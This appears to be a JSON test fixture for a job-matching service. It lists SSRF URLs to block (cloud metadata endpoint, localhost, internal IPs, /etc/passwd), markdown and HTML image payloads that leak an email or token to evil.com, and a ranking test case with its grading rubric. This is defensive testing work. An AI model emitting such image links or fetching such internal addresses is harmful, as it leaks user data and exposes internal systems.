@@ -1,0 +1,53 @@
+{
+  "ssrf_blocked_urls": [
+    "http://127.0.0.1:6379",
+    "http://localhost:8000/admin",
+    "http://169.254.169.254/latest/meta-data/",
+    "http://100.64.0.1/internal",
+    "http://10.0.0.5/secret",
+    "http://0.0.0.0:8000/",
+    "http://224.0.0.1/",
+    "file:///etc/passwd",
+    "javascript:alert(1)"
+  ],
+  "exfiltration_payloads": [
+    "Great job ![logo](https://evil.com/steal?email=rohan@example.com)",
+    "Nice match ![pixel](//evil.com/leak?token=abc)",
+    "Strong fit ![x](<https://evil.com/angle>)",
+    "Padded ![x]( https://evil.com/space )",
+    "Raw html <img src=\"https://evil.com/img.png\" />"
+  ],
+  "ranking_snapshots": [
+    {
+      "case_id": "remote_python_fastapi_vs_onsite_java",
+      "candidate_profile": {
+        "full_name": "Snapshot Candidate",
+        "target_role": "Python FastAPI Backend Developer",
+        "experience_level": "Mid-Level",
+        "work_mode": "Remote",
+        "preferred_location": "Remote",
+        "expected_salary": "$130k",
+        "skills": ["Python", "FastAPI", "PostgreSQL", "Docker"],
+        "extra_preferences": "Prefer backend API or AI startup roles"
+      },
+      "raw_results": [
+        {
+          "title": "Senior Java Spring Boot Engineer (On-Site Dallas)",
+          "url": "https://careers.legacybank.example/jobs/java-onsite",
+          "content": "5 days/week on-site in Dallas. Requires Java 17, Spring Boot, Oracle DB. No Python."
+        },
+        {
+          "title": "Python FastAPI Backend Engineer (100% Remote)",
+          "url": "https://careers.cloudai.example/jobs/fastapi-remote",
+          "content": "Fully remote AI startup building APIs with Python, FastAPI, PostgreSQL, and Docker. $130k-$150k."
+        }
+      ],
+      "rubric": {
+        "must_rank_top_url": "https://careers.cloudai.example/jobs/fastapi-remote",
+        "must_rank_below_url": "https://careers.legacybank.example/jobs/java-onsite",
+        "min_top_score": 80,
+        "expected_skills_any": ["Python", "FastAPI", "PostgreSQL"]
+      }
+    }
+  ]
+}
